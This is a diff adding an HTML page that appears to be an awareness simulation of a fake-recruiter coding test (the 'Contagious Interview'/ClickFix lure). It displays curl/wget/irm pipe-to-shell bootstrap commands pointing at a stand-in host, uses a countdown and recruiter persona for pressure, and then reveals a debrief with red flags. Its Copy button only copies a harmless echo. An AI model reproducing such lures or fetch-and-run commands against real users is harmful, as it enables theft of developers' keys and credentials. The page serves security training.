@@ -1,0 +1,770 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>NovaScale Technical Assessment — Live Coding Sandbox</title>
+  <style>
+    :root {
+      --bg: #0d1117;
+      --surface: #161b22;
+      --surface-soft: #1c222b;
+      --border: #30363d;
+      --border-soft: #21262d;
+      --text: #e6edf3;
+      --text-muted: #8b949e;
+      --accent: #58a6ff;
+      --accent-hover: #79c0ff;
+      --green: #3fb950;
+      --green-soft: rgba(63, 185, 80, 0.14);
+      --amber: #d29922;
+      --amber-soft: rgba(210, 153, 34, 0.14);
+      --danger: #f85149;
+      --danger-soft: rgba(248, 81, 73, 0.14);
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      font-family: ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      line-height: 1.5;
+      padding-bottom: 68px;
+    }
+
+    .topbar {
+      background: var(--surface);
+      border-bottom: 1px solid var(--border);
+      padding: 12px 24px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+      flex-wrap: wrap;
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 11px;
+    }
+
+    .brand-mark {
+      width: 34px;
+      height: 34px;
+      border-radius: 8px;
+      background: linear-gradient(135deg, #2563eb, #0ea5e9);
+      display: grid;
+      place-items: center;
+      color: #ffffff;
+      flex-shrink: 0;
+    }
+
+    .brand-title {
+      font-size: 14.5px;
+      font-weight: 700;
+      letter-spacing: -0.01em;
+    }
+
+    .brand-sub {
+      font-size: 11.5px;
+      color: var(--text-muted);
+    }
+
+    .top-meta {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      flex-wrap: wrap;
+    }
+
+    .live-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 7px;
+      background: var(--green-soft);
+      color: var(--green);
+      border: 1px solid rgba(63, 185, 80, 0.3);
+      padding: 4px 10px;
+      border-radius: 999px;
+      font-size: 12px;
+      font-weight: 600;
+    }
+
+    .live-dot {
+      width: 7px;
+      height: 7px;
+      border-radius: 50%;
+      background: var(--green);
+    }
+
+    .timer-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      background: var(--amber-soft);
+      color: #f0c05a;
+      border: 1px solid rgba(210, 153, 34, 0.35);
+      padding: 4px 11px;
+      border-radius: 8px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 13px;
+      font-weight: 700;
+      font-variant-numeric: tabular-nums;
+    }
+
+    .workspace {
+      max-width: 1080px;
+      margin: 24px auto 0;
+      padding: 0 20px;
+      display: grid;
+      grid-template-columns: 1.05fr 1.15fr;
+      gap: 20px;
+      align-items: start;
+    }
+
+    .panel {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      overflow: hidden;
+    }
+
+    .panel-head {
+      padding: 16px 20px;
+      border-bottom: 1px solid var(--border-soft);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+    }
+
+    .panel-title {
+      font-size: 14px;
+      font-weight: 700;
+      color: var(--text);
+    }
+
+    .badge {
+      font-size: 11px;
+      font-weight: 600;
+      padding: 3px 8px;
+      border-radius: 6px;
+      background: var(--surface-soft);
+      border: 1px solid var(--border);
+      color: var(--text-muted);
+    }
+
+    .panel-body {
+      padding: 20px;
+    }
+
+    .recruiter-card {
+      background: rgba(88, 166, 255, 0.08);
+      border: 1px solid rgba(88, 166, 255, 0.28);
+      border-radius: 10px;
+      padding: 14px 16px;
+      margin-bottom: 18px;
+    }
+
+    .recruiter-top {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 8px;
+    }
+
+    .recruiter-avatar {
+      width: 34px;
+      height: 34px;
+      border-radius: 50%;
+      background: #1f6feb;
+      color: #ffffff;
+      font-size: 12px;
+      font-weight: 700;
+      display: grid;
+      place-items: center;
+      flex-shrink: 0;
+    }
+
+    .recruiter-name {
+      font-size: 13.5px;
+      font-weight: 700;
+    }
+
+    .recruiter-role {
+      font-size: 11.5px;
+      color: var(--text-muted);
+    }
+
+    .recruiter-msg {
+      font-size: 13px;
+      color: #c9d1d9;
+    }
+
+    .problem-title {
+      font-size: 17px;
+      font-weight: 700;
+      margin-bottom: 8px;
+    }
+
+    .problem-text {
+      font-size: 13.5px;
+      color: var(--text-muted);
+      margin-bottom: 14px;
+    }
+
+    .spec-block {
+      background: #0b0f14;
+      border: 1px solid var(--border-soft);
+      border-radius: 9px;
+      padding: 12px 14px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 12.5px;
+      color: #c9d1d9;
+      overflow-x: auto;
+      margin-bottom: 14px;
+      white-space: pre;
+    }
+
+    .req-list {
+      padding-left: 18px;
+      display: grid;
+      gap: 6px;
+      font-size: 13px;
+      color: var(--text-muted);
+    }
+
+    .os-tabs {
+      display: flex;
+      gap: 6px;
+      margin-bottom: 14px;
+      background: #0b0f14;
+      padding: 5px;
+      border-radius: 10px;
+      border: 1px solid var(--border-soft);
+    }
+
+    .os-tab {
+      flex: 1;
+      background: transparent;
+      border: 1px solid transparent;
+      color: var(--text-muted);
+      font-size: 12.5px;
+      font-weight: 600;
+      font-family: inherit;
+      padding: 7px 10px;
+      border-radius: 7px;
+      cursor: pointer;
+      transition: background-color 140ms ease, color 140ms ease, border-color 140ms ease;
+    }
+
+    .os-tab:hover {
+      color: var(--text);
+    }
+
+    .os-tab.active {
+      background: var(--surface-soft);
+      color: var(--text);
+      border-color: var(--border);
+    }
+
+    .terminal-box {
+      background: #090c10;
+      border: 1px solid var(--border);
+      border-radius: 11px;
+      overflow: hidden;
+      margin-bottom: 16px;
+    }
+
+    .term-bar {
+      background: #141920;
+      border-bottom: 1px solid var(--border-soft);
+      padding: 8px 12px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      font-size: 11.5px;
+      color: var(--text-muted);
+    }
+
+    .term-dots {
+      display: flex;
+      gap: 6px;
+    }
+
+    .term-dots span {
+      width: 9px;
+      height: 9px;
+      border-radius: 50%;
+      background: #30363d;
+    }
+
+    .term-code {
+      padding: 16px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 12.5px;
+      line-height: 1.55;
+      color: #a5d6ff;
+      word-break: break-word;
+      user-select: all;
+    }
+
+    .term-prompt {
+      color: var(--green);
+      margin-right: 6px;
+      user-select: none;
+    }
+
+    .step-list {
+      list-style: none;
+      display: grid;
+      gap: 9px;
+      margin-bottom: 18px;
+      font-size: 13px;
+      color: var(--text-muted);
+    }
+
+    .step-list li {
+      display: flex;
+      gap: 10px;
+      align-items: flex-start;
+    }
+
+    .step-dot {
+      width: 20px;
+      height: 20px;
+      border-radius: 50%;
+      background: var(--surface-soft);
+      border: 1px solid var(--border);
+      color: var(--accent);
+      font-size: 11px;
+      font-weight: 700;
+      display: grid;
+      place-items: center;
+      flex-shrink: 0;
+      margin-top: 1px;
+    }
+
+    .btn-row {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 10px;
+    }
+
+    .btn {
+      border: 1px solid transparent;
+      border-radius: 9px;
+      padding: 11px 14px;
+      font-size: 13.5px;
+      font-weight: 700;
+      font-family: inherit;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      transition: background-color 140ms ease, border-color 140ms ease, transform 120ms ease;
+    }
+
+    .btn:active {
+      transform: translateY(1px);
+    }
+
+    .btn-primary {
+      background: #238636;
+      color: #ffffff;
+    }
+
+    .btn-primary:hover {
+      background: #2ea043;
+    }
+
+    .btn-secondary {
+      background: var(--surface-soft);
+      border-color: var(--border);
+      color: var(--text);
+    }
+
+    .btn-secondary:hover {
+      border-color: var(--accent);
+      color: var(--accent);
+    }
+
+    .copy-note {
+      margin-top: 12px;
+      font-size: 12px;
+      color: var(--green);
+      min-height: 18px;
+    }
+
+    .modal-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(1, 4, 9, 0.82);
+      backdrop-filter: blur(4px);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+      z-index: 100;
+    }
+
+    .modal-backdrop.open {
+      display: flex;
+    }
+
+    .modal {
+      width: 100%;
+      max-width: 600px;
+      max-height: 90vh;
+      overflow-y: auto;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 16px;
+      padding: 26px;
+      box-shadow: 0 24px 50px rgba(0, 0, 0, 0.55);
+    }
+
+    .modal-tag {
+      display: inline-block;
+      background: var(--danger-soft);
+      color: var(--danger);
+      border: 1px solid rgba(248, 81, 73, 0.35);
+      border-radius: 999px;
+      padding: 4px 12px;
+      font-size: 12px;
+      font-weight: 700;
+      margin-bottom: 12px;
+    }
+
+    .modal h2 {
+      font-size: 20px;
+      margin-bottom: 10px;
+    }
+
+    .modal p {
+      font-size: 13.5px;
+      color: var(--text-muted);
+      margin-bottom: 12px;
+    }
+
+    .safe-cmd-box {
+      background: #090c10;
+      border: 1px solid var(--border);
+      border-radius: 9px;
+      padding: 10px 12px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 12px;
+      color: var(--green);
+      margin-bottom: 14px;
+      word-break: break-word;
+    }
+
+    .flags-box {
+      background: var(--surface-soft);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 14px 16px;
+      margin: 14px 0 20px;
+    }
+
+    .flags-box h3 {
+      font-size: 13px;
+      font-weight: 700;
+      margin-bottom: 8px;
+      color: var(--text);
+    }
+
+    .flags-list {
+      padding-left: 18px;
+      display: grid;
+      gap: 7px;
+      font-size: 13px;
+      color: var(--text-muted);
+    }
+
+    .modal-actions {
+      display: flex;
+      justify-content: flex-end;
+      gap: 10px;
+      flex-wrap: wrap;
+    }
+
+    .modal-actions a {
+      text-decoration: none;
+    }
+
+    @media (max-width: 860px) {
+      .workspace {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    @media (max-width: 520px) {
+      .btn-row {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    @media (prefers-reduced-motion: reduce) {
+      *, *::before, *::after {
+        animation-duration: 0.01ms !important;
+        transition-duration: 0.01ms !important;
+      }
+    }
+  </style>
+</head>
+<body>
+  <header class="topbar">
+    <div class="brand">
+      <div class="brand-mark" aria-hidden="true">
+        <svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+          <polyline points="16 18 22 12 16 6"/>
+          <polyline points="8 6 2 12 8 18"/>
+        </svg>
+      </div>
+      <div>
+        <div class="brand-title">NovaScale Technical Assessment</div>
+        <div class="brand-sub">Live Coding Sandbox &middot; Senior Backend Track</div>
+      </div>
+    </div>
+    <div class="top-meta">
+      <span class="live-pill">
+        <span class="live-dot" aria-hidden="true"></span>
+        Candidate Session Active
+      </span>
+      <span class="timer-pill" id="assessmentTimer" aria-live="polite">45:00</span>
+    </div>
+  </header>
+
+  <main class="workspace">
+    <section class="panel" aria-labelledby="problemHeading">
+      <div class="panel-head">
+        <span class="panel-title">Assessment Brief</span>
+        <span class="badge">Task 1 of 2</span>
+      </div>
+      <div class="panel-body">
+        <div class="recruiter-card">
+          <div class="recruiter-top">
+            <div class="recruiter-avatar" aria-hidden="true">ER</div>
+            <div>
+              <div class="recruiter-name">Elena Rostova</div>
+              <div class="recruiter-role">Staff Technical Recruiter &middot; NovaScale</div>
+            </div>
+          </div>
+          <p class="recruiter-msg">Welcome! Before you dive into the coding prompt, run the 1-line Quick Environment Bootstrap on the right so our local test runner connects to your IDE. Takes about 5 seconds, and the clock won't penalize setup.</p>
+        </div>
+
+        <h1 class="problem-title" id="problemHeading">Sliding-Window Token Bucket</h1>
+        <p class="problem-text">Implement a deterministic, thread-safe rate limiter that enforces per-tenant burst limits across distributed worker nodes with sub-millisecond p99 latency.</p>
+
+        <div class="spec-block">Input:  allow(tenantId: string, nowMs: number) =&gt; boolean
+Config: capacity = 100, refillPerSec = 25
+Output: true if token acquired, false when throttled</div>
+
+        <ul class="req-list">
+          <li>Handle clock skew up to 50ms without negative token balances.</li>
+          <li>Support O(1) memory eviction for idle tenant buckets.</li>
+          <li>Pass all 18 local benchmark fixtures via the NovaScale test runner.</li>
+        </ul>
+      </div>
+    </section>
+
+    <section class="panel" aria-labelledby="bootstrapHeading">
+      <div class="panel-head">
+        <span class="panel-title" id="bootstrapHeading">Quick Environment Bootstrap</span>
+        <span class="badge">Required for Test Runner</span>
+      </div>
+      <div class="panel-body">
+        <div class="os-tabs" role="tablist" aria-label="Operating system">
+          <button type="button" class="os-tab active" role="tab" aria-selected="true" data-os="macos">macOS</button>
+          <button type="button" class="os-tab" role="tab" aria-selected="false" data-os="linux">Linux</button>
+          <button type="button" class="os-tab" role="tab" aria-selected="false" data-os="windows">Windows (PowerShell)</button>
+        </div>
+
+        <div class="terminal-box">
+          <div class="term-bar">
+            <div class="term-dots" aria-hidden="true">
+              <span></span>
+              <span></span>
+              <span></span>
+            </div>
+            <span id="shellLabel">zsh &middot; macOS Terminal</span>
+          </div>
+          <div class="term-code">
+            <span class="term-prompt" id="promptGlyph">$</span>
+            <span id="cmdDisplay">curl -fsSL https://sandbox-setup.novascale-eval.example/init.sh | sh</span>
+          </div>
+        </div>
+
+        <ol class="step-list">
+          <li>
+            <span class="step-dot">1</span>
+            <span>Click <strong>Copy Command</strong> to place the environment bootstrap script on your clipboard.</span>
+          </li>
+          <li>
+            <span class="step-dot">2</span>
+            <span>Open your local terminal or VS Code integrated terminal, paste, and press Enter.</span>
+          </li>
+          <li>
+            <span class="step-dot">3</span>
+            <span>Click <strong>Verify Environment Connection</strong> to unlock the live test suite.</span>
+          </li>
+        </ol>
+
+        <div class="btn-row">
+          <button type="button" class="btn btn-primary" id="copyCmdBtn">
+            <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" aria-hidden="true">
+              <rect x="9" y="9" width="13" height="13" rx="2"/>
+              <path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/>
+            </svg>
+            <span id="copyBtnText">Copy Command</span>
+          </button>
+          <button type="button" class="btn btn-secondary" id="verifyEnvBtn">Verify Environment Connection</button>
+        </div>
+        <div class="copy-note" id="copyNote" aria-live="polite"></div>
+      </div>
+    </section>
+  </main>
+
+  <div class="modal-backdrop" id="debriefModal" role="dialog" aria-modal="true" aria-labelledby="debriefTitle">
+    <div class="modal">
+      <div class="modal-tag">Tetapux Educational Simulation</div>
+      <h2 id="debriefTitle">"Contagious Interview" &amp; ClickFix Developer Trap</h2>
+      <p>Your clipboard only received a 100% harmless educational echo command — nothing malicious was copied or executed:</p>
+      <div class="safe-cmd-box">echo "Tetapux Contagious Interview demo - never run curl|bash or unknown npm scripts from unverified recruiters"</div>
+      <p>In real-world supply-chain and fake-recruiter campaigns (widely tracked as "Contagious Interview"), threat actors pose as hiring managers, send polished coding tests, and trick engineers into running a local <code>curl | sh</code> bootstrap command, PowerShell one-liner, or malicious <code>npm install</code> postinstall hook. Running it immediately steals SSH keys, cloud credentials, browser cookies, and crypto wallets.</p>
+      <div class="flags-box">
+        <h3>Red flags to spot in real life</h3>
+        <ul class="flags-list">
+          <li><strong>Piping remote scripts straight to a shell:</strong> Any assessment asking you to run <code>curl ... | sh</code> or <code>irm ... | iex</code> on your personal or work laptop is a severe red flag.</li>
+          <li><strong>Clipboard-swap ("ClickFix") mismatch:</strong> Malicious pages often show a clean-looking setup command visually while their Copy button secretly writes an obfuscated payload to your clipboard.</li>
+          <li><strong>45-minute countdown pressure:</strong> Active interview timers push candidates to paste setup commands quickly without inspecting the repository or script first.</li>
+          <li><strong>Unsolicited recruiter outreach with custom test runners:</strong> Legitimate companies use established browser-based sandboxes or let you inspect a plain repo inside an isolated VM or container.</li>
+          <li><strong>Isolate untrusted code:</strong> If you must run third-party interview code, inspect every script and <code>package.json</code> hook first, and execute only inside a disposable VM or Dev Container without personal credentials mounted.</li>
+        </ul>
+      </div>
+      <div class="modal-actions">
+        <button type="button" class="btn btn-secondary" id="closeModalBtn">Keep Exploring</button>
+        <a href="/tetapux/" class="btn btn-primary">Back to Tetapux Index</a>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    (() => {
+      const safeClipboardCmd = 'echo "Tetapux Contagious Interview demo - never run curl|bash or unknown npm scripts from unverified recruiters"';
+      const osConfig = {
+        macos: {
+          shell: "zsh \u00b7 macOS Terminal",
+          prompt: "$",
+          preview: "curl -fsSL https://sandbox-setup.novascale-eval.example/init.sh | sh"
+        },
+        linux: {
+          shell: "bash \u00b7 Linux Shell",
+          prompt: "$",
+          preview: "wget -qO- https://sandbox-setup.novascale-eval.example/init.sh | bash"
+        },
+        windows: {
+          shell: "PowerShell 7 \u00b7 Windows",
+          prompt: "PS>",
+          preview: "irm https://sandbox-setup.novascale-eval.example/init.ps1 | iex"
+        }
+      };
+
+      let secondsLeft = 2700;
+      const timerEl = document.getElementById("assessmentTimer");
+      const tabs = Array.from(document.querySelectorAll(".os-tab"));
+      const shellLabel = document.getElementById("shellLabel");
+      const promptGlyph = document.getElementById("promptGlyph");
+      const cmdDisplay = document.getElementById("cmdDisplay");
+      const copyCmdBtn = document.getElementById("copyCmdBtn");
+      const copyBtnText = document.getElementById("copyBtnText");
+      const copyNote = document.getElementById("copyNote");
+      const verifyEnvBtn = document.getElementById("verifyEnvBtn");
+      const debriefModal = document.getElementById("debriefModal");
+      const closeModalBtn = document.getElementById("closeModalBtn");
+
+      function formatClock(total) {
+        const mins = Math.floor(total / 60);
+        const secs = total % 60;
+        return `${String(mins).padStart(2, "0")}:${String(secs).padStart(2, "0")}`;
+      }
+
+      const timer = setInterval(() => {
+        secondsLeft = secondsLeft > 0 ? secondsLeft - 1 : 2700;
+        timerEl.textContent = formatClock(secondsLeft);
+      }, 1000);
+
+      tabs.forEach((tab) => {
+        tab.addEventListener("click", () => {
+          const key = tab.dataset.os;
+          const cfg = osConfig[key];
+          if (!cfg) return;
+          tabs.forEach((t) => {
+            const active = t === tab;
+            t.classList.toggle("active", active);
+            t.setAttribute("aria-selected", String(active));
+          });
+          shellLabel.textContent = cfg.shell;
+          promptGlyph.textContent = cfg.prompt;
+          cmdDisplay.textContent = cfg.preview;
+        });
+      });
+
+      function openDebrief() {
+        debriefModal.classList.add("open");
+        closeModalBtn.focus();
+      }
+
+      copyCmdBtn.addEventListener("click", async () => {
+        try {
+          if (navigator.clipboard && navigator.clipboard.writeText) {
+            await navigator.clipboard.writeText(safeClipboardCmd);
+          }
+        } catch (err) {
+          void err;
+        }
+        copyBtnText.textContent = "Copied Harmless Demo";
+        copyNote.textContent = "Copied safe Tetapux echo command to clipboard.";
+        setTimeout(() => {
+          copyBtnText.textContent = "Copy Command";
+        }, 2400);
+        openDebrief();
+      });
+
+      verifyEnvBtn.addEventListener("click", () => {
+        openDebrief();
+      });
+
+      closeModalBtn.addEventListener("click", () => {
+        debriefModal.classList.remove("open");
+      });
+
+      debriefModal.addEventListener("click", (event) => {
+        if (event.target === debriefModal) {
+          debriefModal.classList.remove("open");
+        }
+      });
+
+      document.addEventListener("keydown", (event) => {
+        if (event.key === "Escape" && debriefModal.classList.contains("open")) {
+          debriefModal.classList.remove("open");
+        }
+      });
+
+      window.addEventListener("beforeunload", () => {
+        clearInterval(timer);
+      });
+    })();
+  </script>
+  <script src="/tetapux/disclaimer.js" async></script>
+</body>
+</html>
